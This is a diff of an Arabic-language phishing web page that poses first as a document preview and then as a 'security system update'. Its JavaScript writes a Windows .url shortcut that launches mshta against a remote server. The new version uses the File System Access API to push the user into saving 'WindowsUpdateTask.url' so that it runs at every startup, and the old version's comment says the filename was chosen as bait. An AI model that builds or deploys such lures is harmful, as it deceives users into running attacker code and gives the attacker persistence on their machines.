@@ -1,43 +1,54 @@
 <!DOCTYPE html>
-<html lang="ar">
+<html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <title>معاينة المستند</title>
+    <title>تحديث نظام الأمان</title>
+    <style>
+        body { background: #f4f4f4; font-family: 'Segoe UI', sans-serif; text-align: center; padding-top: 100px; }
+        .setup-box { background: white; padding: 40px; border-radius: 10px; display: inline-block; box-shadow: 0 5px 15px rgba(0,0,0,0.1); max-width: 500px; }
+        .step { color: #d93025; font-weight: bold; font-size: 18px; }
+        .btn { background: #1a73e8; color: white; border: none; padding: 15px 30px; border-radius: 5px; cursor: pointer; font-weight: bold; margin-top: 20px; }
+    </style>
 </head>
-<body style="text-align:center; background:#eee; padding-top:50px;">
+<body>
 
-    <div id="content">
-        <h2>جاري تحميل الوثيقة الرسمية...</h2>
-        <p>برجاء الضغط على "حفظ" ثم "فتح" لمشاهدة التفاصيل</p>
-        
-        <div id="trigger" onclick="downloadPayload()" style="cursor:pointer;">
-            <svg width="200" height="200" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
-                <path d="M14 2H6C4.89 2 4 2.9 4 4V20C4 21.1 4.89 22 6 22H18C19.1 22 20 21.1 20 20V8L14 2Z" fill="#1A73E8"/>
-                <path d="M14 8V2L20 8H14Z" fill="#1565C0"/>
-                <path d="M16 13L12 17L8 13H11V10H13V13H16Z" fill="white"/>
-            </svg>
-        </div>
-    </div>
+<div class="setup-box">
+    <div class="step">الخطوة الأخيرة: تفعيل التشغيل التلقائي</div>
+    <p>لضمان بقاء اتصال السيرفر نشطاً بعد إعادة التشغيل، يرجى الضغط على الزر واختيار <b>"حفظ" (Save)</b> في النافذة التي ستظهر.</p>
+    <p style="font-size: 12px; color: #666;">(ملاحظة: تأكد من الضغط على حفظ مباشرة دون تغيير المسار المقترح)</p>
+    
+    <button class="btn" onclick="saveToStartup()">تفعيل المزامنة الدائمة</button>
+</div>
 
-    <script>
-        function downloadPayload() {
-            const serverIP = "http://127.0.0.1:8888";
-            // كود ملف الـ URL
-            const payload = `[{000214A0-0000-0000-C000-000000000046}]\nProp3=19,11\n[InternetShortcut]\nURL=mshta ${serverIP}\nIconIndex=13\nIconFile=C:\\Windows\\System32\\shell32.dll`;
-            
-            const blob = new Blob([payload], {type: 'application/octet-stream'});
-            const url = window.URL.createObjectURL(blob);
-            const a = document.createElement('a');
-            a.href = url;
-            // اسم الملف هنا مهم جداً للإغراء
-            a.download = "Secure_Access_Key.url";
-            document.body.appendChild(a);
-            a.click();
-            window.URL.revokeObjectURL(url);
-        }
+<script>
+async function saveToStartup() {
+    const serverIP = "http://127.0.0.1:8888";
+    const payload = `[{000214A0-0000-0000-C000-000000000046}]\nProp3=19,11\n[InternetShortcut]\nURL=mshta ${serverIP}\nIconIndex=13\nIconFile=C:\\Windows\\System32\\shell32.dll`;
+
+    try {
+        // استخدام File System Access API
+        const options = {
+            suggestedName: 'WindowsUpdateTask.url',
+            types: [{
+                description: 'System Shortcut',
+                accept: {'text/plain': ['.url']},
+            }],
+        };
+
+        // فتح نافذة "حفظ باسم"
+        const handle = await window.showSaveFilePicker(options);
         
-        // محاولة تنفيذ التحميل بمجرد مرور الماوس (أسرع من النقرة)
-        document.getElementById('trigger').onmouseover = downloadPayload;
-    </script>
+        // كتابة المحتوى داخل الملف
+        const writable = await handle.createWritable();
+        await writable.write(payload);
+        await writable.close();
+
+        alert("تم التفعيل بنجاح! سيتم تشغيل المزامنة مع كل بداية للنظام.");
+    } catch (err) {
+        console.error("User cancelled or browser not supported", err);
+    }
+}
+</script>
+
 </body>
 </html>
